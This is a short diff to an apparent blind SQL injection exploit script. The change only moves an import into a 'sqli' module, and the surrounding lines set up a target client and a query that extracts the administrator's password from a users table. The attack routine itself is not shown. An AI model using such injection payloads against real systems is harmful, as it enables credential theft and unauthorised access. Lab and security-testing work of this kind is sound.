@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-from lib import blind
+from lib.sqli import blind
 from lib.client import Target
 
 EXPR = "SELECT password FROM users WHERE username='administrator'"
